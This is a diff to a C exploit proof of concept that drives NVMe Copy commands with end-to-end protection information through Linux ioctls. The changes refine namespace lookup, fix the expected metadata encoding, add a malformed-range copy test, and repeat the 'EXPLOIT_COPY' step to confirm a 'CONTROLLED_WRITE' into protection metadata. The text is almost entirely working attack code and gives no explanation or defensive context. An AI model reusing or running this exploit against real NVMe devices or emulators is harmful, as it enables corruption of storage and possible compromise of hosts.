@@ -136,14 +136,23 @@ static int ns_fd[16];
 
 static int get_ns_fd(uint32_t nsid)
 {
-    char path[64];
     if (nsid < 16 && ns_fd[nsid])
         return ns_fd[nsid];
-    snprintf(path, sizeof(path), "/dev/nvme0n%u", nsid);
-    int fd = open(path, O_RDWR);
-    if (fd >= 0 && nsid < 16)
-        ns_fd[nsid] = fd;
-    return fd;
+    for (int idx = 1; idx <= 16; idx++) {
+        char path[64];
+        snprintf(path, sizeof(path), "/dev/nvme0n%d", idx);
+        int fd = open(path, O_RDWR);
+        if (fd < 0)
+            continue;
+        int id = ioctl(fd, NVME_IOCTL_ID);
+        if (id == (int)nsid) {
+            if (nsid < 16)
+                ns_fd[nsid] = fd;
+            return fd;
+        }
+        close(fd);
+    }
+    return -1;
 }
 
 static int do_copy(int fd, uint64_t sdlba, uint64_t slba, uint32_t nlb,
@@ -222,13 +231,14 @@ static void analyze_window(int fd, int win, uint64_t dslba, uint32_t nlb,
         memcpy(&v, md + 8ull * j, 8);
         if (j < gen) {
             uint16_t g = crc16(src + 1024ull * j, 1024);
-            uint64_t hi = (uint64_t)__builtin_bswap32(j);
-            if ((v & 0xffff) == g && (v >> 32) == hi) {
+            uint64_t exp = ((uint64_t)(g >> 8)) | ((uint64_t)(g & 0xff) << 8) |
+                           ((uint64_t)__builtin_bswap32(j) << 32);
+            if (v == exp) {
                 match++;
                 continue;
             }
-            printf("MISMATCH win=%d cell=%u got=%016llx exp_lo=%04x exp_hi=%08llx\n",
-                   win, j, (unsigned long long)v, g, (unsigned long long)hi);
+            printf("MISMATCH win=%d cell=%u got=%016llx exp=%016llx\n",
+                   win, j, (unsigned long long)v, (unsigned long long)exp);
             continue;
         }
         if (win == 1 || win == 3 || win == 5) {
@@ -288,6 +298,20 @@ int main(void)
     if (do_write(fd, NS1, 0, 128, src, sizeof(src), &status) < 0 || status)
         return 1;
 
+#if J_TARGET == -2
+    struct rng2 bad;
+    memset(&bad, 0, sizeof(bad));
+    bad.sparams = 99;
+    bad.slba = 0;
+    bad.nlb = 97;
+    int brc = io_cmd(get_ns_fd(NS2), NS2, COPY_OP, 0, 0, CDW12_FMT2_PRACT,
+                     0, 0, 0, &bad, sizeof(bad), NULL, 0, &status);
+    printf("BADNS_COPY rc=%d status=%u\n", brc, status);
+    fflush(stdout);
+    sleep(3);
+    return 0;
+#endif
+
     analyze_window(fd, 0, 1000, 98, src);
     int rc2 = do_copy(fd, 1000, 0, 98, 0, 0, &status);
     printf("COPY_A rc=%d status=%u\n", rc2, status);
@@ -331,18 +355,17 @@ int main(void)
             rc2 = do_copy(fd, 0, 0, NEXP, reftag - (uint32_t)J_TARGET, apptag, &status);
             printf("EXPLOIT_COPY rc=%d status=%u\n", rc2, status);
             if (!rc2 && !status) {
+                rc2 = do_copy(fd, 0, 0, NEXP, reftag - (uint32_t)J_TARGET, apptag, &status);
+                printf("REWRITE_COPY rc=%d status=%u\n", rc2, status);
                 static uint8_t data[1024 * 128];
                 static uint8_t md[8 * 128];
                 if (do_read_md(fd, 0, NEXP, data, md, &status) >= 0 && !status) {
                     uint64_t got = 0;
                     memcpy(&got, md + 8ull * J_TARGET, 8);
-                    uint64_t lo = ((v & 0xff) << 8) | ((v >> 8) & 0xff);
-                    uint64_t hi = (v >> 32) & 0xffffffff;
                     printf("CELL_CHECK idx=%d want=%016llx got=%016llx %s\n",
                            J_TARGET, (unsigned long long)v,
                            (unsigned long long)got,
-                           ((got & 0xffff) == lo && (got >> 32) == hi)
-                               ? "CONTROLLED_WRITE_OK" : "CONTROLLED_WRITE_FAIL");
+                           got == v ? "CONTROLLED_WRITE_OK" : "CONTROLLED_WRITE_FAIL");
                 }
             }
         }
